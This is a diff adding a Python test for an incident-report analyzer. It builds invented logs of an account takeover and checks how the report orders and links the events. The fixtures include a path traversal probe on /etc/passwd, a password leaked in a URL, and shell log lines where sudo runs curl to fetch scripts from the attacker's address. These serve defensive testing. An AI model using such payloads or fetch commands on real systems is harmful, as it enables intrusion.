@@ -1,0 +1,157 @@
+"""Stage 11.8 (Z, owner 2026-12-11): forest to tree. The report opens with the most likely scenario built from the
+onsets of the key entity (new sources, spikes), linked only through shared entities; activity present from the
+start is the baseline. Invented fixtures only (documentation addresses, example values).
+
+The story the report must tell (the known truth of the case):
+- all period: the account jdoe signs in to the web portal from the office address, and a scanner probes the portal
+  with path traversal; that is the baseline;
+- day 6: a request to the portal from an address never seen before carries jdoe's password in clear;
+- day 9: a source that never held jdoe (vault audit) holds jdoe from that same address, with a spike;
+- two hours later: a shell source never seen before holds a session of jdoe from that address and a download from it;
+- day 12: a mail source never seen before holds jdoe, with no other entity in common (it links to nothing).
+"""
+import json
+import re
+import shutil
+import sys
+import tempfile
+import unittest
+from datetime import datetime, timezone
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parents[1]
+sys.path.insert(0, str(ROOT))
+sys.path.insert(0, str(ROOT / "tests"))
+
+from test_mapper_stream import stream_copy  # noqa: E402
+
+from voyager import analyzers  # noqa: E402
+
+KEY = "jdoe"
+OFFICE, SCANNER, ATTACKER = "203.0.113.10", "198.51.100.200", "198.51.100.77"
+PASSWORD = "Zq7mPw2xLk9"
+H0 = int(datetime(2026, 10, 1, tzinfo=timezone.utc).timestamp())
+DAYS = 14
+
+
+def iso(h, m=0):
+    return datetime.fromtimestamp(H0 + h * 3600 + m * 60, timezone.utc).strftime("%Y-%m-%dT%H:%M:%S.000+00:00")
+
+
+def web(h, m, ip, path):
+    return {"_time": iso(h, m), "host": "portal-01", "index": "web", "sourcetype": "access",
+            "_raw": f'{ip} - - [x] "GET {path} HTTP/1.1" 200 512 "-" "agent"'}
+
+
+def build_story(src):
+    src = Path(src)
+    src.mkdir(parents=True)
+    (src / "case.json").write_text(json.dumps({"seeds": [{"value": KEY, "slug": "01_jdoe", "earliest": "-14d",
+                                                          "latest": "now", "done": True}]}), encoding="utf-8")
+    raws = {"web__access": ({"index": "web", "sourcetype": "access"}, []),
+            "vault__audit": ({"index": "vault", "sourcetype": "audit"}, []),
+            "os__shell": ({"index": "os", "sourcetype": "shell"}, []),
+            "mail__smtp": ({"index": "mail", "sourcetype": "smtp"}, [])}
+    w = raws["web__access"][1]
+    for h in range(0, DAYS * 24, 6):                               # baseline: jdoe at work, all period
+        w.append(web(h, 5, OFFICE, f"/portal/home?user={KEY}"))
+    for h in range(1, DAYS * 24, 7):                               # baseline: a scanner, all period
+        w.append(web(h, 9, SCANNER, f"/portal/..%2f..%2f..%2fetc%2fpasswd?user={KEY}"))
+    w.append(web(150, 20, ATTACKER, f"/portal/login?user={KEY}&password={PASSWORD}"))       # the leak, day 6
+    v = raws["vault__audit"][1]
+    for i in range(40):                                            # day 9: a new source, with a spike
+        v.append({"_time": iso(216, i), "host": "vault-01", "index": "vault", "sourcetype": "audit",
+                  "_raw": f"op=read path=secret/prod/db{i % 4} user={KEY} remote_addr={ATTACKER} result=ok"})
+    v.append({"_time": iso(215, 58), "host": "vault-01", "index": "vault", "sourcetype": "audit",
+              "_raw": f"op=login user={KEY} remote_addr={ATTACKER} result=ok"})
+    s = raws["os__shell"][1]
+    s.append({"_time": iso(218, 2), "host": "app-02", "index": "os", "sourcetype": "shell",
+              "_raw": f"sshd[811]: Accepted password for {KEY} from {ATTACKER} port 50211 ssh2"})
+    for i in range(12):
+        s.append({"_time": iso(218, 5 + i), "host": "app-02", "index": "os", "sourcetype": "shell",
+                  "_raw": f"sudo: {KEY} : TTY=pts/0 ; COMMAND=/usr/bin/curl -s http://{ATTACKER}/x{i}.sh"})
+    raws["mail__smtp"][1].append({"_time": iso(290, 0), "host": "mx-01", "index": "mail", "sourcetype": "smtp",
+                                  "_raw": f"from=<{KEY}@corp.example> size=2048 status=sent"})
+    st1 = {}
+    for name, (meta, rows) in raws.items():
+        for r in rows:
+            hh = datetime.fromisoformat(r["_time"].replace(".000+00:00", "+00:00")).replace(minute=0, second=0)
+            k = (meta["index"], meta["sourcetype"], hh.strftime("%Y-%m-%dT%H:%M:%S.000+00:00"))
+            st1[k] = st1.get(k, 0) + 1
+        f = src / "seeds" / "01_jdoe" / "raw" / name
+        f.mkdir(parents=True)
+        (f / "node.json").write_text(json.dumps(meta), encoding="utf-8")
+        (f / "part-0001.jsonl").write_text("".join(json.dumps(r) + "\n" for r in rows), encoding="utf-8")
+    d = src / "seeds" / "01_jdoe" / "stage1"
+    d.mkdir(parents=True)
+    (d / "part-0001.jsonl").write_text("".join(
+        json.dumps({"index": i, "sourcetype": st, "_time": t, "count": str(n)}) + "\n"
+        for (i, st, t), n in sorted(st1.items())), encoding="utf-8")
+
+
+def section(text, start, end="\n## "):
+    i = text.index(start)
+    j = text.find(end, i + len(start))
+    return text[i:j if j >= 0 else len(text)]
+
+
+class StoryTest(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.tmp = tempfile.mkdtemp()
+        src = Path(cls.tmp) / "src"
+        build_story(src)
+        cls.ed = Path(cls.tmp) / "case"
+        stream_copy(src, cls.ed)
+        cls.out = Path(cls.tmp) / "out"
+        cls.out.mkdir()
+        an = analyzers.discover(None)["incident"]
+        an.analyze(an.events(cls.ed), cls.out, {"title": "Case: Incident report", "entities_dir": str(cls.ed)})
+        cls.md = (cls.out / "incident_report.md").read_text(encoding="utf-8")
+        cls.raw = (cls.out / "incident_report.html").read_text(encoding="utf-8")
+        cls.story = section(cls.md, "## What happened")
+        cls.lines = [ln for ln in cls.story.splitlines() if re.match(r"\d+\. ", ln)]
+
+    @classmethod
+    def tearDownClass(cls):
+        shutil.rmtree(cls.tmp, ignore_errors=True)
+
+    def line(self, needle):
+        got = [ln for ln in self.lines if needle in ln]
+        self.assertEqual(len(got), 1, (needle, self.story))
+        return got[0]
+
+    def test_the_scenario_comes_first(self):                                   # Z6
+        self.assertEqual(re.findall(r"^## .*", self.md, re.M)[0], "## What happened")
+        self.assertLess(self.raw.index("<h2>What happened</h2>"), self.raw.index("<h2>Timeline</h2>"))
+
+    def test_the_onsets_in_order(self):                                        # Z1
+        order = [next(i for i, ln in enumerate(self.lines) if s in ln)
+                 for s in ("web · access", "vault · audit", "os · shell", "mail · smtp")]
+        self.assertEqual(order, sorted(order), self.story)
+        self.assertIn("first", self.line("vault · audit"))                    # a source that never held jdoe
+        self.assertIn("spike", self.line("vault · audit"))
+
+    def test_links_name_their_shared_entity(self):                             # Z5
+        for s in ("vault · audit", "os · shell"):
+            ln = self.line(s)
+            self.assertIn(ATTACKER, ln)
+            self.assertIn("shown", ln)
+        self.assertIn("no shared entity", self.line("mail · smtp"))
+
+    def test_the_leak_is_the_earlier_item_the_address_leads_back_to(self):     # Z4, Z5
+        ln = self.line("web · access")
+        self.assertIn(ATTACKER, ln)
+        self.assertRegex(ln, r"(?i)password|credential")
+        self.assertNotIn(PASSWORD, self.story)                                 # in clear only in Credentials found
+
+    def test_the_scanning_is_the_baseline_not_the_entry(self):                 # Z4
+        self.assertNotIn("Path traversal", "\n".join(self.lines))
+        base = [ln for ln in self.story.splitlines() if ln.startswith("Baseline")]
+        self.assertEqual(len(base), 1, self.story)
+        self.assertIn("web · access", base[0])
+        self.assertIn("Path traversal", base[0])
+
+
+if __name__ == "__main__":
+    unittest.main()
